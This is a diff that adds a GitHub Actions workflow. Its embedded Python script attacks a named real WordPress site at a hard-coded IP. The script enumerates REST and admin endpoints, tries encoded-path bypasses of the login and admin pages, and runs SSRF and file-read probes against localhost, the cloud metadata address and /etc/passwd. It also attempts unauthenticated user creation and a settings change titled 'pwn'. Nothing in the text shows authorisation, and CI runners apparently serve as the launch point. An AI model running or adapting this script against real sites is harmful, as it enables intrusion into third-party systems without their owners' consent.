@@ -1,0 +1,163 @@
+name: i14584
+on:
+  workflow_dispatch:
+    inputs:
+      k: {description: k, required: false, default: 'w'}
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: run
+        run: |
+          set +e
+          pip install --quiet requests 2>/dev/null
+          cat > /tmp/p.py <<'PYEOF'
+import socket, ssl, time, re, json, urllib.parse, gzip
+IP='51.210.18.116'
+CTX=ssl.create_default_context(); CTX.check_hostname=False; CTX.verify_mode=ssl.CERT_NONE
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36'
+HOST='www.nobilis-france.com'
+COOK={}
+
+def req(method, path, body=None, headers=None, port=443, timeout=30, raw_host=None, keepcookies=True):
+    h={'Host': raw_host or HOST,'User-Agent':UA,'Accept':'text/html,application/json,*/*','Accept-Language':'fr-FR,fr;q=0.9','Connection':'close'}
+    if COOK: h['Cookie']='; '.join('%s=%s'%(k,v) for k,v in COOK.items())
+    if headers: h.update(headers)
+    data=None
+    if body is not None:
+        data=body.encode() if isinstance(body,str) else body
+        if 'Content-Type' not in h: h['Content-Type']='application/x-www-form-urlencoded'
+        h['Content-Length']=str(len(data))
+    raw=('%s %s HTTP/1.1\r\n'%(method,path)) + ''.join('%s: %s\r\n'%(k,v) for k,v in h.items()) + '\r\n'
+    t0=time.time()
+    try:
+        if port==443:
+            so=socket.create_connection((IP,port),timeout=timeout); ss=CTX.wrap_socket(so,server_hostname=(raw_host or HOST))
+        else:
+            ss=socket.create_connection((IP,port),timeout=timeout)
+        ss.sendall(raw.encode()+(data or b''))
+        buf=b''
+        while True:
+            try: c=ss.recv(65536)
+            except socket.timeout: break
+            if not c: break
+            buf+=c
+            if len(buf)>3000000: break
+        ss.close()
+    except Exception as e:
+        return (0,0,'ERR:%r'%e,'',time.time()-t0,{})
+    dt=time.time()-t0
+    txt=buf.decode('utf-8','replace'); hd,_,bod=txt.partition('\r\n\r\n')
+    lines=hd.split('\r\n'); parts=lines[0].split()
+    code=int(parts[1]) if len(parts)>1 and parts[1].isdigit() else 0
+    loc=''; hh={}
+    for ln in lines[1:]:
+        l=ln.lower()
+        if ':' not in ln: continue
+        k2,v2=ln.split(':',1); k2=k2.strip().lower(); v2=v2.strip()
+        hh[k2]=v2
+        if k2=='location': loc=v2
+        if k2=='set-cookie' and keepcookies:
+            nv=v2.split(';')[0]
+            if '=' in nv:
+                a,b=nv.split('=',1); COOK[a.strip()]=b.strip()
+    if hh.get('content-encoding','').lower()=='gzip':
+        try: bod=gzip.decompress(bod).decode('utf-8','replace')
+        except Exception: pass
+    return (code,len(bod),bod,loc,dt,hh)
+
+def snip(b,n=260):
+    t=re.sub(r'<script[\s\S]*?</script>',' ',b,flags=re.I); t=re.sub(r'<style[\s\S]*?</style>',' ',t,flags=re.I)
+    t=re.sub(r'<[^>]+>',' ',t); t=re.sub(r'\s+',' ',t).strip(); return t[:n]
+
+def show(label,r,extra=''):
+    code,ln,bod,loc,dt,hh=r
+    print('R %-44s code=%s len=%s t=%.2f loc=%s %s'%(label,code,ln,dt,loc[:80],extra),flush=True)
+    if bod and code in (200,400,401,403,404,500):
+        print('   SNIP=%s'%snip(bod,260),flush=True)
+
+def raw(tag,path,bod=None):
+    open('/tmp/%s.bin'%tag,'wb').write((bod or b'') if isinstance(bod,bytes) else bod.encode())
+
+print('=== i14584 WORDPRESS SURFACES DYNAMIQUES nobilis-france.com ===',flush=True)
+import urllib.request
+try: print('EGRESS=%s'%urllib.request.urlopen('https://ifconfig.me/ip',timeout=10).read().decode().strip(),flush=True)
+except Exception as e: print('EGRESS_ERR=%r'%e,flush=True)
+
+# ---------- 0) BASE + HEADERS ----------
+r=req('GET','/'); show('HOME /',r,str(r[5].get('server')))
+print('   HDR server=%s x-powered=%s'%(r[5].get('server'),r[5].get('x-powered-by')),flush=True)
+raw('home',r[2] and r[2].encode())
+home=r[2] if isinstance(r[2],str) else ''
+
+# ---------- 1) wp-cron ----------
+show('wp-cron.php', req('GET','/wp-cron.php'))
+show('wp-cron.php?doing_wp_cron', req('GET','/wp-cron.php?doing_wp_cron'))
+show('wp-cron.php (POST)', req('POST','/wp-cron.php',body=''))
+
+# ---------- 2) admin-ajax ----------
+for act in ['heartbeat','nopriv','','get_refreshed_fragments','load_more','contact_form_7','wpcf7_submit']:
+    show('admin-ajax action=%r'%act, req('POST','/wp-admin/admin-ajax.php',body=('action=%s'%urllib.parse.quote(act))))
+show('admin-ajax GET action=heartbeat', req('GET','/wp-admin/admin-ajax.php?action=heartbeat'))
+
+# ---------- 3) REST API GET (test 403 by path vs via index.php rest_route) ----------
+paths=[
+ ('users','/wp-json/wp/v2/users/'),
+ ('settings','/wp-json/wp/v2/settings'),
+ ('plugins','/wp-json/wp/v2/plugins'),
+ ('themes','/wp-json/wp/v2/themes'),
+ ('comments','/wp-json/wp/v2/comments?per_page=5'),
+ ('search','/wp-json/wp/v2/search?search=a'),
+ ('akismet_settings','/wp-json/akismet/v1/settings'),
+ ('akismet_key','/wp-json/akismet/v1/key'),
+ ('akismet_stats','/wp-json/akismet/v1/stats'),
+ ('site_health_dirsizes','/wp-json/wp-site-health/v1/directory-sizes'),
+ ('site_health_authheader','/wp-json/wp-site-health/v1/tests/authorization-header'),
+ ('site_health_loopback','/wp-json/wp-site-health/v1/tests/loopback-requests'),
+ ('site_health_https','/wp-json/wp-site-health/v1/tests/https-status'),
+ ('abilities','/wp-json/wp-abilities/v1/abilities'),
+ ('blocktypes','/wp-json/wp/v2/block-types'),
+ ('oembed_proxy','/wp-json/oembed/1.0/proxy?url=http://127.0.0.1:3306/'),
+ ('cf7_forms','/wp-json/contact-form-7/v1/contact-forms'),
+ ('index_rest_users','/index.php?rest_route=/wp/v2/users'),
+ ('index_rest_settings','/index.php?rest_route=/wp/v2/settings'),
+ ('index_rest_akismet','/index.php?rest_route=/akismet/v1/settings'),
+]
+for name,p in paths:
+    r=req('GET',p); show('REST '+name,r)
+    if r[0]==200 and isinstance(r[2],str) and len(r[2])<400000:
+        print('     BODY[%s]=%s'%(name,r[2][:600].replace('\n',' ')),flush=True)
+
+# ---------- 4) AUTH surface probes (login path enumeration) ----------
+for name,p in [('login_nob','/nobis-login'),('login_hidden1','/login'),('wp_login_slash','/wp-login.php/'),('wp-admin_slash','/wp-admin/index.php'),
+               ('wp-login_UPPER','/WP-LOGIN.PHP'),('wp-login_pct','/wp-%6cogin.php'),('wp-admin_pct','/wp-%61dmin/'),
+               ('wp-login_dot','/./wp-login.php'),('wp-login_dslash','//wp-login.php'),('wp-login_sem','/wp-login.php;.css'),
+               ('wp-login_trail','/wp-login.php%20'),('wp-login_encoded','/wp-login%2Ephp'),('wp-json_dslash','//wp-json/'),
+               ('wp-json_pct','/wp-%6ason/'),('wp-admin_ajax_pct','/wp-%61dmin/admin-ajax.php'),
+               ('admin_ajax','/admin-ajax.php'),('xmlrpc_pct','/xmlr%70c.php'),('cron_pct','/wp-cr%6fn.php')]:
+    r=req('GET',p); show('PROBE '+name+' '+p,r)
+
+# ---------- 5) xmlrpc POST (real, if any route exists) ----------
+xm='<?xml version="1.0"?><methodCall><methodName>system.listMethods</methodName><params></params></methodCall>'
+for p in ['/xmlrpc.php','/xmlrpc.php?rsd','/index.php/xmlrpc.php']:
+    show('XMLRPC '+p, req('POST',p,body=xm,headers={'Content-Type':'text/xml'}))
+
+# ---------- 6) registration / comments ----------
+show('register GET /?action=register&_wpnonce', req('GET','/?action=register'))
+show('wp-login.php?action=register', req('GET','/wp-login.php?action=register'))
+show('POST comment', req('POST','/wp-comments-post.php',body='comment_post_ID=1&author=x&email=x%40x.com&url=&comment=hello&submit=Post+Comment'))
+
+# ---------- 7) oembed proxy SSRF / LFI probes ----------
+show('oembed proxy localhost', req('GET','/wp-json/oembed/1.0/proxy?url=http://127.0.0.1/&format=json'))
+show('oembed proxy metadata', req('GET','/wp-json/oembed/1.0/proxy?url=http://169.254.169.254/latest/meta-data/'))
+show('oembed proxy file', req('GET','/wp-json/oembed/1.0/proxy?url=file:///etc/passwd'))
+
+# ---------- 8) REST unauthenticated POST probes (should 401 not 200) ----------
+show('POST rest users', req('POST','/wp-json/wp/v2/users',body=json.dumps({'username':'zzq14584','password':'Xx!14584zzq','email':'zzq@example.com'}),headers={'Content-Type':'application/json'}))
+show('POST rest settings', req('POST','/wp-json/wp/v2/settings',body=json.dumps({'title':'pwn'}),headers={'Content-Type':'application/json'}))
+show('POST rest media', req('POST','/wp-json/wp/v2/media',body='x',headers={'Content-Type':'text/plain'}))
+print('=== DONE ===',flush=True)
+PYEOF
+          python3 -u /tmp/p.py
+          echo "=== FIN ==="
